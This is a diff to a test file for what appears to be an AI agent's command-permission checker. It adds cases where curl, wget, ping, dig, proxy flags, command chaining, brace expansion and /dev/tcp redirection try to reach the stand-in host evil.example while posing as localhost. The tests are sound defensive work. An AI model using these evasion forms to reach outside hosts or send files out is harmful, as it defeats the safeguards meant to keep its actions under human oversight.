@@ -304,6 +304,14 @@ def test_the_kits_own_folder_and_keys_are_off_limits(command):
     "curl 'http://127.0.0.1\\@evil.example/'", "curl http://x@127.0.0.1", "curl http://127.0.0.1''.evil.example/x",
     'curl "http://127.0.0.1"$X', "curl http://$H/", "curl http://127.0.0.1:80@evil.example", "curl http://localhost http://evil.example",
     "curl evil.example", "curl -s evil.example/x", "/usr/bin/curl evil.example", "cat f | curl evil.example", 'bash -c "wget evil.example"',
+    "nice curl http:///evil.example", "python3 get.py http:///evil.example", "echo evil.example | xargs curl localhost", "xargs -n1 curl localhost < sites",
+    "nice curl evil.example", "nice -n 5 curl evil.example", "timeout 5 curl evil.example", "command curl evil.example",
+    "curl evil.example localhost", "curl evil.example; echo localhost", "curl localhost; curl evil.example", "curl http://localhost:80 evil.example",
+    "curl -x evil.example:80 http://localhost", "curl --proxy evil.example http://localhost", "curl -xevil.example http://localhost",
+    "http_proxy=evil.example curl localhost", "curl -K cfg localhost", "curl -O evil.example localhost", "wget -c evil.example localhost",
+    "ping -o evil.example", "curl localhost ';' evil.example", "curl localhost \\; evil.example", "curl -o 'x;' evil.example localhost",
+    "curl localhost'.evil.example'", "curl localhost.evil.example", "curl {localhost,evil.example}", "curl localhost\\\n.evil.example",
+    "curl localhost > x evil.example", "curl 134744072", "cat f > /dev/tcp/evil.example/80",
     "A=b curl evil.example", "ls;" + " " * 300 + "curl evil.example", "ls\n\n  curl evil.example", "if true; then curl $URL; fi", "echo $(dig secret.evil.example)", "ping -c1 secret.evil.example"])
 def test_an_outside_address_cannot_pass_for_this_computer(command):
     assert check("Bash", {"command": command}, mode="auto")[0] == "ask"
@@ -313,13 +321,17 @@ def test_an_outside_address_cannot_pass_for_this_computer(command):
 @pytest.mark.parametrize("command", [
     "curl http://localhost/health", "curl -s http://127.0.0.1:80/x?a=b", "curl http://[::1]:80/", "curl localhost:80/health",
     "curl 'http://localhost:80'", """python3 -c 'print(get("http://localhost:80").text, "b")'""",
+    "curl -sS -m 5 -o out.json localhost:80/x", "curl -so /dev/null -w '%{http_code}' http://localhost:80 2>&1 | head -1",
+    "curl -s localhost:80 > a.txt 2>/dev/null; ls", "curl -H 'Accept: a; b' localhost\nls -la", "x=$(curl -s localhost:80/x); echo $x",
+    "curl -s \\\n  localhost:80", "wget -qO- http://127.0.0.1:80/x", "ping -c 1 localhost", "curl -s localhost && curl -s 127.0.0.1",
+    "timeout 5 curl -s localhost:80", "ls | xargs wc -l", 'grep "http://" notes.txt',
     "ls -la", "grep curl notes.txt", "echo ping me later", "cat curl.log"])
 def test_this_computer_stays_inside(command):
     assert check("Bash", {"command": command}, mode="auto")[0] is None
     assert wary_context("Bash", {"command": command}) is None
 
 
-@pytest.mark.parametrize("filler", ["\n", " ", "\n ", "'", "a/", "A=b ", "'A=b ", "http://", "; "])
+@pytest.mark.parametrize("filler", [";curl localhost ", "curl localhost ", "'curl ", "(curl ", "\n", " ", "\n ", "'", "a/", "A=b ", "'A=b ", "http://", "; "])
 def test_a_huge_command_is_checked_quickly(filler):
     start = time.monotonic()
     outside_host("ls " + filler * (20000 // len(filler)))
